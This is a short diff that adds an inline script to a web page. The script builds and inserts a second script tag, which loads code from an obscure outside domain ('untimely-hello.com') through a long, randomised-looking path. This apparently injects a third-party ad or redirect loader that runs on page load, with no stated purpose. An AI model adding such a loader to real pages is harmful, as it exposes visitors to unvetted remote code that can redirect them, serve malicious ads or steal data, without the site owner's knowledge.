@@ -1,0 +1,12 @@
+<script>
+(function(ekethz){
+var d = document,
+    s = d.createElement('script'),
+    l = d.currentScript || d.scripts[d.scripts.length - 1];
+s.settings = ekethz || {};
+s.src = "\/\/untimely-hello.com\/bVXVV\/s.dQG\/lZ0VYgWQcb\/SeFms9fu\/ZtUVljk-P\/TIct3\/Mgj\/UM1\/NHzNcxtUNgz\/ccy\/NaTTUh4-MCQd";
+s.async = true;
+s.referrerPolicy = 'no-referrer-when-downgrade';
+l.parentNode.insertBefore(s, l);
+})({})
+</script>
